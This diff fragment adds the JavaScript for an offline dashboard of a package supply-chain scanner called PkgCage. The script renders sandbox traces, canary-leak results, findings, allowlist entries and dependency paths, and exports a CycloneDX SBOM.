+        : `<tr><td colspan="4" class="empty-state">No canary exfiltration recorded in this snapshot.</td></tr>`;
+
+      const sink = r.sink_log || [];
+      document.getElementById("sink-tbody").innerHTML = sink.length
+        ? sink.map(s => `
+          <tr>
+            <td class="mono" style="font-size:12px">${esc(s.timestamp_ms)} ms</td>
+            <td><span class="badge b-neutral mono">${esc(s.protocol)}</span></td>
+            <td style="font-size:12px"><div class="mono" style="font-weight:600">${esc(s.destination)}</div><div class="pkg-cell-sub mono">${esc(s.detail)}</div></td>
+            <td>${s.canary_match ? `<span class="badge b-critical">${esc(s.encoding)}</span>` : `<span class="badge b-neutral">logged</span>`}</td>
+          </tr>
+        `).join("")
+        : `<tr><td colspan="4" class="empty-state">No outbound DNS or HTTP traffic captured by the sink.</td></tr>`;
+
+      const runs = r.sandbox_runs || [];
+      const sel = document.getElementById("trace-pkg-select");
+      const wrap = document.getElementById("trace-container");
+      if (!runs.length) {
+        sel.innerHTML = `<option value="">None</option>`;
+        wrap.innerHTML = `<div class="empty-state">No sandbox runs recorded in this snapshot.</div>`;
+        return;
+      }
+      sel.innerHTML = runs.map(run => `<option value="${esc(run.package_id)}" ${state.selectedTracePkg === run.package_id ? "selected" : ""}>${esc(run.package_id.replace(/^(npm:|pypi:)/, ""))}</option>`).join("");
+      const active = runs.find(run => run.package_id === state.selectedTracePkg) || runs[0];
+      state.selectedTracePkg = active.package_id;
+      const lim = active.limits || {};
+      wrap.innerHTML = `
+        <div class="d-card" style="margin-bottom:12px">
+          <div class="kv-grid">
+            <div class="kv-k">Image digest</div><div class="kv-v mono">${esc(active.image)}</div>
+            <div class="kv-k">Execution phase</div><div class="kv-v mono">${esc(active.phase)}</div>
+            <div class="kv-k">Limits (SEC-2..4)</div><div class="kv-v mono">${esc(lim.user)} · ${esc(lim.memory)} · ${esc(lim.cpus)} CPU · ${esc(lim.pids)} PIDs · cap_drop=${esc(lim.cap_drop)} · ${esc(lim.timeout_s)}s timeout</div>
+            <div class="kv-k">Duration / Status</div><div class="kv-v mono">${esc(fmtDuration(active.duration_ms))} · ${esc(active.status)}</div>
+          </div>
+        </div>
+        <div class="trace-list">
+          ${(active.events || []).map(ev => `
+            <div class="trace-line ${esc(ev.flag)}">
+              <span style="color:var(--fg-subtle)">+${esc(ev.t_ms)}ms</span>
+              <span style="color:var(--fg-subtle)">pid:${esc(ev.pid || "-")}</span>
+              <span style="font-weight:700;color:${ev.flag === "critical" ? "var(--crit)" : ev.flag === "warn" ? "var(--med)" : "var(--allow)"}">${esc(ev.syscall)}</span>
+              <span class="trace-detail">${esc(ev.detail)}</span>
+            </div>
+          `).join("")}
+        </div>
+      `;
+    }
+
+    // Scan & Policy View
+    function renderPolicy() {
+      const r = state.report;
+      const stages = r.summary.stages || [];
+      const maxDur = Math.max(1, ...stages.map(s => s.duration_ms));
+      document.getElementById("total-duration-label").textContent = `Total: ${fmtDuration(r.scan.duration_ms)}`;
+      document.getElementById("stages-container").innerHTML = `<div class="stage-list">${stages.map(s => `
+        <div class="stage-row">
+          <div style="font-weight:600">${esc(s.name)}</div>
+          <div class="stage-track"><div class="stage-fill ${s.status === "warning" ? "warning" : ""}" style="width:${Math.max(2, (s.duration_ms / maxDur) * 100)}%"></div></div>
+          <div class="mono" style="text-align:right;color:var(--fg-muted)">${esc(fmtDuration(s.duration_ms))}</div>
+          <div class="stage-detail">${esc(s.detail || "")}</div>
+        </div>
+      `).join("")}</div>`;
+
+      const cfg = r.configuration;
+      document.getElementById("config-container").innerHTML = `
+        <div class="kv-grid">
+          <div class="kv-k">Config branch</div><div class="kv-v mono">${esc(cfg.source_branch || "main")}:pkgcage.yml</div>
+          <div class="kv-k">Fail threshold</div><div class="kv-v mono">${esc(cfg.threshold)} (${esc(r.scan.threshold_score || 60)}+)</div>
+          <div class="kv-k">allow_incomplete</div><div class="kv-v mono">${esc(String(cfg.allow_incomplete))}</div>
+          <div class="kv-k">Private patterns</div><div class="kv-v mono">${esc((cfg.private_name_patterns || []).join(", ") || "none")}</div>
+          <div class="kv-k">Skipped checks</div><div class="kv-v">${(r.scan.skipped_checks || []).length ? esc(r.scan.skipped_checks.join("; ")) : "None"}</div>
+        </div>
+      `;
+
+      const al = cfg.allowlist || [];
+      document.getElementById("allowlist-tbody").innerHTML = al.length
+        ? al.map(a => `
+          <tr>
+            <td class="mono" style="font-weight:600">${esc(a.ecosystem)}:${esc(a.name)}@${esc(a.version)}</td>
+            <td class="mono" style="font-size:11.5px;overflow-wrap:anywhere;max-width:220px">${esc(a.integrity)}</td>
+            <td style="font-size:12.5px">${esc(a.reason)}</td>
+            <td class="mono" style="font-size:12px">${esc(a.approver)}</td>
+            <td class="mono" style="font-size:12px">${esc(a.expiry)}</td>
+          </tr>
+        `).join("")
+        : `<tr><td colspan="5" class="empty-state">No allowlist entries configured in this snapshot.</td></tr>`;
+
+      const hits = {};
+      (r.findings || []).forEach(f => {
+        if (f.signal_key) hits[f.signal_key] = (hits[f.signal_key] || 0) + 1;
+      });
+      document.getElementById("rules-tbody").innerHTML = RULE_SPECS.map(rs => `
+        <tr>
+          <td><div style="font-weight:500">${esc(rs.label)}</div><div class="pkg-cell-sub">${esc(rs.note)}</div></td>
+          <td class="mono" style="font-weight:700;white-space:nowrap">${esc(rs.points)}</td>
+          <td class="mono">${hits[rs.key] ? `<span class="badge b-allowlisted">${esc(hits[rs.key])}</span>` : `<span style="color:var(--fg-subtle)">0</span>`}</td>
+        </tr>
+      `).join("");
+    }
+
+    // Detail Drawer
+    function openDrawer(pkgId, triggerEl) {
+      const r = state.report;
+      const pkg = (r.packages || []).find(p => p.id === pkgId);
+      if (!pkg) return;
+      state.selectedPkgId = pkgId;
+      state.lastFocusEl = triggerEl || document.activeElement;
+      renderPackageTable();
+
+      document.getElementById("drawer-badges").innerHTML = statusBadgeHtml(pkg);
+      document.getElementById("drawer-title").textContent = `${pkg.name}@${pkg.version}`;
+      document.getElementById("drawer-subtitle").textContent = `${pkg.ecosystem} · ${pkg.direct ? "Direct dependency" : "Transitive dependency"} · ${pkg.analysis_status}`;
+
+      const fs = (r.findings || []).filter(f => f.package_id === pkg.id);
+      const run = (r.sandbox_runs || []).find(s => s.package_id === pkg.id);
+      const canaries = (r.canaries || []).filter(c => c.package_id === pkg.id);
+      const m = pkg.metadata || {};
+
+      const pathsHtml = (pkg.paths || []).map(p =>
+        `<div class="path-chain">${p.map((hop, idx) => `<span class="path-hop ${idx === p.length - 1 ? "leaf" : ""}">${esc(hop.replace(/^(npm:|pypi:)/, ""))}</span>${idx < p.length - 1 ? '<span style="color:var(--fg-subtle)" aria-hidden="true">&rarr;</span>' : ""}`).join("")}</div>`
+      ).join("");
+
+      const allowSnippet = pkg.allowlist_blocked
+        ? `<div class="d-card crit"><strong>Allowlist Blocked (BR-8)</strong><div style="font-size:12.5px;margin-top:4px">${esc(pkg.allowlist_blocked_reason || "Canary leaks and integrity hash mismatches cannot be allowlisted.")}</div></div>`
+        : pkg.allowlisted && pkg.allowlist_entry
+        ? `<div class="d-card allow"><strong>Allowlisted in ${esc(r.configuration.source_branch || "main")}:pkgcage.yml (BR-7)</strong>
+            <div class="kv-grid" style="margin-top:8px">
+              <div class="kv-k">Approver</div><div class="kv-v mono">${esc(pkg.allowlist_entry.approver)}</div>
+              <div class="kv-k">Expiry</div><div class="kv-v mono">${esc(pkg.allowlist_entry.expiry)}</div>
+              <div class="kv-k">Reason</div><div class="kv-v">${esc(pkg.allowlist_entry.reason)}</div>
+              <div class="kv-k">Pinned hash</div><div class="kv-v mono" style="font-size:11.5px">${esc(pkg.allowlist_entry.integrity)}</div>
+            </div>
+           </div>`
+        : "";
+
+      const incompleteHtml = pkg.analysis_status === "incomplete"
+        ? `<div class="d-card inc"><strong>Incomplete Analysis (BR-5)</strong><div style="font-size:12.5px;margin-top:4px">${esc(pkg.incomplete_reason || "Required analysis stage did not finish.")}</div></div>`
+        : "";
+
+      const findingsHtml = fs.length
+        ? fs.map(f => `
+          <div class="finding-item">
+            <div class="finding-item-head">
+              <div style="display:flex;align-items:center;gap:6px;flex-wrap:wrap">
+                <span class="badge b-stage-${esc(f.stage)}">${esc(f.stage)}</span>
+                <span class="mono" style="font-size:12px;font-weight:700">${esc(f.rule_id)}</span>
+              </div>
+              <span class="mono" style="font-weight:700;font-size:12.5px">${f.forces_score !== null && f.forces_score !== undefined ? "Score &rarr; " + esc(f.forces_score) : "+" + esc(f.points) + " pts"}</span>
+            </div>
+            <div class="finding-title">${esc(f.title)}</div>
+            <div style="font-size:12.5px;color:var(--fg-muted)">${esc(f.evidence.summary)}</div>
+            ${f.evidence.file ? `<div class="mono" style="font-size:11.5px;color:var(--allow)">${esc(f.evidence.file)}${f.evidence.line ? ":" + esc(f.evidence.line) : ""}</div>` : ""}
+            ${f.evidence.snippet ? `<pre class="snippet">${esc(f.evidence.snippet)}</pre>` : ""}
+            ${(f.evidence.decoded_layers || []).map(l => `<pre class="snippet" style="border-color:var(--med-border);color:#fde68a">${esc(l)}</pre>`).join("")}
+            <div style="font-size:12px;color:#cbd5e1;margin-top:2px"><strong>Action:</strong> ${esc(f.suggested_action)}</div>
+          </div>
+        `).join("")
+        : `<div class="d-card" style="color:var(--fg-muted);font-size:12.5px">No findings recorded for this package. ${esc(r.scan.clean_run_notice)}</div>`;
+
+      const sampleYaml = !pkg.allowlist_blocked && pkg.score >= 30 && !pkg.allowlisted
+        ? `<div class="d-section"><h3>Draft Allowlist Entry (pkgcage.yml on base branch)</h3>
+            <pre class="snippet">- ecosystem: ${esc(pkg.ecosystem)}
+  name: "${esc(pkg.name)}"
+  version: "${esc(pkg.version)}"
+  integrity: "${esc(pkg.integrity || "sha512-REQUIRED")}"
+  reason: "Replace with reviewed justification"
+  approver: "@code-owner"
+  expiry: "2027-03-20"  # max 90 days (BR-6)</pre></div>`
+        : "";
+
+      document.getElementById("drawer-body").innerHTML = `
+        <div class="d-section">
+          <h3>Risk Score &amp; Rule Proof (BR-1 &ndash; BR-3)</h3>
+          <div class="d-card">
+            <div class="score-hero">
+              <div class="score-dial ${esc(pkg.severity)}">${esc(pkg.score)}</div>
+              <div>
+                <div style="font-weight:700;font-size:14px">${esc(pkg.severity.toUpperCase())} &middot; Raw sum: <span class="mono">${esc(pkg.raw_score)}</span></div>
+                <div style="font-size:12.5px;color:var(--fg-muted);margin-top:3px">${esc(pkg.score_rule_note || "Sum of matched signals, each counted once, capped at 100 (BR-1).")}</div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        ${allowSnippet}
+        ${incompleteHtml}
+
+        <div class="d-section">
+          <h3>Suggested Action</h3>
+          <div class="d-card" style="font-size:13px">${esc(pkg.suggested_action || "No action required.")}</div>
+        </div>
+
+        <div class="d-section">
+          <div style="display:flex;align-items:center;justify-content:space-between">
+            <h3>Dependency Path from Root (FR-7)</h3>
+            <button type="button" class="btn btn-sm" id="drawer-highlight-btn">Highlight in graph</button>
+          </div>
+          <div class="d-card">${pathsHtml || '<span style="color:var(--fg-muted)">Root package</span>'}${pkg.cycle_note ? `<div style="margin-top:8px;font-size:12px;color:var(--med)">${esc(pkg.cycle_note)}</div>` : ""}</div>
+        </div>
+
+        <div class="d-section">
+          <h3>Evidence &amp; Findings (${fs.length})</h3>
+          ${findingsHtml}
+        </div>
+
+        ${run ? `
+          <div class="d-section">
+            <h3>Sandbox Trace (${esc(fmtDuration(run.duration_ms))})</h3>
+            <div class="trace-list">
+              ${(run.events || []).map(ev => `
+                <div class="trace-line ${esc(ev.flag)}">
+                  <span style="color:var(--fg-subtle)">+${esc(ev.t_ms)}ms</span>
+                  <span style="color:var(--fg-subtle)">pid:${esc(ev.pid || "-")}</span>
+                  <span style="font-weight:700;color:${ev.flag === "critical" ? "var(--crit)" : ev.flag === "warn" ? "var(--med)" : "var(--allow)"}">${esc(ev.syscall)}</span>
+                  <span class="trace-detail">${esc(ev.detail)}</span>
+                </div>
+              `).join("")}
+            </div>
+            ${canaries.length ? `<div style="font-size:12px;color:var(--fg-muted);margin-top:4px">Canaries: ${canaries.map(c => `<span class="mono">${esc(c.name)}</span> (${c.matched ? `<strong class="c-crit">LEAKED ${esc((c.encodings || []).join("/"))}</strong>` : "not leaked"})`).join(", ")}</div>` : ""}
+          </div>
+        ` : ""}
+
+        <div class="d-section">
+          <h3>Package Metadata (Escaped Text &middot; SEC-8)</h3>
+          <div class="d-card">
+            <div class="kv-grid">
+              <div class="kv-k">Description</div><div class="kv-v">${esc(pkg.description || "—")}</div>
+              <div class="kv-k">Source</div><div class="kv-v mono">${esc(pkg.source)}</div>
+              <div class="kv-k">Integrity</div><div class="kv-v mono" style="font-size:11.5px">${esc(pkg.integrity || "none")} ${pkg.integrity ? `<button type="button" class="btn btn-sm btn-ghost" id="copy-hash-btn" style="padding:1px 6px;min-height:22px">Copy</button>` : ""}</div>
+              ${m.published_at ? `<div class="kv-k">Published</div><div class="kv-v mono">${esc(m.published_at)} (${esc(m.age_hours)}h old)</div>` : ""}
+              ${m.publisher ? `<div class="kv-k">Publisher</div><div class="kv-v mono">${esc(m.publisher)}${(m.previous_publishers && m.previous_publishers.length) ? ` (prev: ${esc(m.previous_publishers.join(", "))})` : ""}</div>` : ""}
+              ${m.similar_to ? `<div class="kv-k">Similar to</div><div class="kv-v mono">${esc(m.similar_to)} (distance ${esc(m.dl_distance)})</div>` : ""}
+              ${m.repository ? `<div class="kv-k">Repository</div><div class="kv-v mono">${esc(m.repository)}${m.repo_stars !== undefined ? ` (${esc(m.repo_stars)} stars${m.repo_manifest_name ? `, manifest: ${esc(m.repo_manifest_name)}` : ""})` : ""}</div>` : ""}
+              ${pkg.normalized_name ? `<div class="kv-k">Normalized (EC-6)</div><div class="kv-v mono">${esc(pkg.normalized_name)}</div>` : ""}
+            </div>
+          </div>
+        </div>
+
+        ${sampleYaml}
+      `;
+
+      const hl = document.getElementById("drawer-highlight-btn");
+      if (hl) hl.addEventListener("click", () => {
+        state.highlightedNodeId = pkg.id;
+        switchTab("overview");
+        closeDrawer();
+        renderGraph();
+        updatePathToast(pkg.id);
+      });
+      const cp = document.getElementById("copy-hash-btn");
+      if (cp) cp.addEventListener("click", async () => {
+        try {
+          await navigator.clipboard.writeText(pkg.integrity);
+          showToast("Copied integrity hash");
+        } catch (_) {
+          showToast("Hash displayed above (clipboard blocked offline)");
+        }
+      });
+
+      document.getElementById("drawer").classList.add("open");
+      document.getElementById("drawer").setAttribute("aria-hidden", "false");
+      document.getElementById("drawer-backdrop").classList.add("open");
+      document.getElementById("drawer-backdrop").setAttribute("aria-hidden", "false");
+      document.getElementById("drawer-close").focus();
+    }
+
+    function closeDrawer() {
+      const d = document.getElementById("drawer");
+      if (!d.classList.contains("open")) return;
+      d.classList.remove("open");
+      d.setAttribute("aria-hidden", "true");
+      document.getElementById("drawer-backdrop").classList.remove("open");
+      document.getElementById("drawer-backdrop").setAttribute("aria-hidden", "true");
+      state.selectedPkgId = null;
+      renderPackageTable();
+      if (state.lastFocusEl && typeof state.lastFocusEl.focus === "function") {
+        state.lastFocusEl.focus();
+      }
+    }
+
+    function switchTab(tabId) {
+      state.tab = tabId;
+      document.querySelectorAll(".tab-btn").forEach(b => {
+        b.setAttribute("aria-selected", String(b.getAttribute("data-tab") === tabId));
+      });
+      ["overview", "findings", "sandbox", "policy"].forEach(t => {
+        document.getElementById("view-" + t).hidden = (t !== tabId);
+      });
+      if (tabId === "overview") setTimeout(fitGraph, 20);
+    }
+
+    function buildSbom(r) {
+      const eco = r.scan.ecosystem === "pypi" ? "pypi" : "npm";
+      const purlOf = p => {
+        if (eco === "npm" && p.name.startsWith("@")) {
+          const [sc, nm] = p.name.split("/");
+          return `pkg:npm/${encodeURIComponent(sc)}/${nm}@${p.version}`;
+        }
+        return `pkg:${eco}/${encodeURIComponent(p.normalized_name || p.name)}@${p.version}`;
+      };
+      const pkgMap = new Map((r.packages || []).map(p => [p.id, purlOf(p)]));
+      const depMap = new Map();
+      (r.edges || []).forEach(e => {
+        if (e.cycle || e.from === "unknown") return;
+        const fromRef = e.from === r.scan.project_name ? r.scan.project_name : pkgMap.get(e.from);
+        const toRef = pkgMap.get(e.to);
+        if (!fromRef || !toRef) return;
+        if (!depMap.has(fromRef)) depMap.set(fromRef, []);
+        depMap.get(fromRef).push(toRef);
+      });
+      return {
+        bomFormat: "CycloneDX",
+        specVersion: "1.5",
+        version: 1,
+        metadata: {
+          timestamp: r.scan.ended_at,
+          tools: [{ vendor: "PkgCage", name: "pkgcage", version: r.scan.tool_version }],
+          component: { type: "application", "bom-ref": r.scan.project_name, name: r.scan.project_name, version: "1.0.0" }
+        },
+        components: (r.packages || []).map(p => ({
+          type: "library",
+          "bom-ref": purlOf(p),
+          name: p.name,
+          version: p.version,
+          purl: purlOf(p)
+        })),
+        dependencies: Array.from(depMap.entries()).map(([ref, dependsOn]) => ({ ref, dependsOn }))
+      };
+    }
+
+    function downloadJson(obj, filename) {
+      const blob = new Blob([JSON.stringify(obj, null, 2)], { type: "application/json" });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = filename;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      setTimeout(() => URL.revokeObjectURL(url), 500);
+      showToast(`Downloaded ${filename}`);
+    }
+
+    // Wire up events
+    function bindEvents() {
+      document.getElementById("snapshot-select").addEventListener("change", e => {
+        const idx = Number(e.target.value);
+        if (state.snapshots[idx]) setReport(state.snapshots[idx], idx);
+      });
+
+      document.getElementById("open-json-btn").addEventListener("click", () => {
+        document.getElementById("file-input").click();
+      });
+      document.getElementById("file-input").addEventListener("change", e => {
+        const file = e.target.files && e.target.files[0];
+        if (!file) return;
+        const reader = new FileReader();
+        reader.onload = () => {
+          try {
+            const parsed = JSON.parse(String(reader.result));
+            if (!parsed || !parsed.scan || !Array.isArray(parsed.packages)) {
+              showToast("Invalid report.json: missing scan or packages fields");
+              return;
+            }
+            const sel = document.getElementById("snapshot-select");
+            const opt = document.createElement("option");
+            const newIdx = state.snapshots.length;
+            opt.value = String(newIdx);
+            opt.textContent = `Local: ${file.name}`;
+            state.snapshots.push(parsed);
+            sel.appendChild(opt);
+            sel.value = String(newIdx);
+            setReport(parsed, newIdx);
+            showToast(`Loaded local file ${file.name} offline`);
+          } catch (_) {
+            showToast("Could not parse JSON file");
+          }
+        };
+        reader.readAsText(file);
+        e.target.value = "";
+      });
+
+      document.getElementById("export-json-btn").addEventListener("click", () => downloadJson(state.report, "report.json"));
+      document.getElementById("export-sbom-btn").addEventListener("click", () => downloadJson(buildSbom(state.report), "sbom.cdx.json"));
+
+      document.querySelectorAll(".tab-btn").forEach(btn => {
+        btn.addEventListener("click", () => switchTab(btn.getAttribute("data-tab")));
+      });
+
+      document.getElementById("pkg-search").addEventListener("input", e => {
+        state.pkgSearch = e.target.value;
+        renderPackageTable();
+      });
+      document.getElementById("finding-search").addEventListener("input", e => {
+        state.findingSearch = e.target.value;
+        renderFindingsTable();
+      });
+
+      document.querySelectorAll("[data-sort]").forEach(btn => {
+        btn.addEventListener("click", () => {
+          const k = btn.getAttribute("data-sort");
+          if (state.sortKey === k) state.sortDir = state.sortDir === "asc" ? "desc" : "asc";
+          else { state.sortKey = k; state.sortDir = k === "name" ? "asc" : "desc"; }
+          renderPackageTable();
+        });
+      });
+
+      document.querySelectorAll("[data-gmode]").forEach(btn => {
+        btn.addEventListener("click", () => {
+          state.graphMode = btn.getAttribute("data-gmode");
+          document.querySelectorAll("[data-gmode]").forEach(b => b.classList.toggle("btn-active", b === btn));
+          renderGraph();
+          fitGraph();
+        });
+      });
+
+      document.getElementById("g-zoom-in").addEventListener("click", () => {
+        state.graphView.scale = Math.min(2.2, state.graphView.scale * 1.18);
+        applyGraphTransform();
+      });
+      document.getElementById("g-zoom-out").addEventListener("click", () => {
+        state.graphView.scale = Math.max(0.35, state.graphView.scale / 1.18);
+        applyGraphTransform();
+      });
+      document.getElementById("g-fit").addEventListener("click", fitGraph);
+
+      // Graph drag pan
+      const wrap = document.getElementById("graph-wrap");
+      let drag = null;
+      wrap.addEventListener("pointerdown", e => {
+        if (e.target.closest("[data-node-pkg]") || e.target.closest(".path-toast")) return;
+        drag = { x: e.clientX, y: e.clientY, tx: state.graphView.tx, ty: state.graphView.ty };
+        wrap.classList.add("dragging");
+        wrap.setPointerCapture(e.pointerId);
+      });
+      wrap.addEventListener("pointermove", e => {
+        if (!drag) return;
+        state.graphView.tx = drag.tx + (e.clientX - drag.x);
+        state.graphView.ty = drag.ty + (e.clientY - drag.y);
+        applyGraphTransform();
+      });
+      const endDrag = () => { drag = null; wrap.classList.remove("dragging"); };
+      wrap.addEventListener("pointerup", endDrag);
+      wrap.addEventListener("pointercancel", endDrag);
+
+      document.getElementById("trace-pkg-select").addEventListener("change", e => {
+        state.selectedTracePkg = e.target.value;
+        renderSandboxAndSink();
+      });
+
+      document.getElementById("drawer-close").addEventListener("click", closeDrawer);
+      document.getElementById("drawer-backdrop").addEventListener("click", closeDrawer);
+      document.addEventListener("keydown", e => {
+        if (e.key === "Escape") closeDrawer();
+      });
+
+      window.addEventListener("resize", () => {
+        if (state.tab === "overview") fitGraph();
+      });
+    }
+
+    loadSnapshots();
+    bindEvents();
+  })();
+  </script>
+</body>
+</html>
